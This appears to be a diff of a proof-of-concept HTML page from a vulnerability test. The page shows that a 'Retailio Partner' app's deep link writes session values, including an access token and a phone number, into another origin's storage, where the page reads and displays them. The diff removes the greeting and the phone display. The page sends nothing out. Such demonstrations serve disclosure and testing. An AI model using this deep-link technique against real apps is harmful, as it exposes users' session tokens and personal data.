@@ -8,8 +8,6 @@
     .row { margin-bottom: 10px; }
     .label { color: #6cf; }
     .warn { color: #f55; font-weight: bold; }
-    .hello { color: #ff0; font-weight: bold; font-size: 1.1em; }
-    #out { white-space: pre-wrap; word-break: break-all; }
   </style>
 </head>
 <body>
@@ -18,11 +16,6 @@
   <p>If the Retailio Partner app opened this via the vulnerable deep link,
      the real session's values should appear below -- because the app wrote
      them into THIS origin's storage before navigating here.</p>
-
-  <!-- Greeting / phone display -->
-  <div id="greeting" class="hello"></div>
-  <div id="phoneRow" class="row"></div>
-
   <div id="out"></div>
 
   <script>
@@ -42,34 +35,20 @@
 
     var out = document.getElementById('out');
     var foundToken = false;
-    var phoneValue = null;
 
     keysToCheck.forEach(function (pair) {
       var store = pair[0] === 'localStorage' ? window.localStorage : window.sessionStorage;
       var value = store.getItem(pair[1]);
-
       var row = document.createElement('div');
       row.className = 'row';
       row.innerHTML = '<span class="label">' + pair[0] + '.' + pair[1] + '</span> = ' +
                       (value === null ? '(not present)' : value);
       out.appendChild(row);
-
       if (pair[1] === 'ngStorage-accessToken' && value) {
         foundToken = true;
       }
-      if (pair[1] === 'userMobileNumber' && value) {
-        phoneValue = value;
-      }
     });
 
-    // --- Greeting + phone (display only, never sent anywhere) ---
-    document.getElementById('greeting').textContent = 'Hello';
-
-    var phoneRow = document.getElementById('phoneRow');
-    phoneRow.innerHTML = '<span class="label">phone on file for this test session</span> = ' +
-      (phoneValue === null ? '(not present)' : phoneValue);
-
-    // --- Verdict ---
     var verdict = document.createElement('div');
     verdict.className = 'row warn';
     verdict.textContent = foundToken
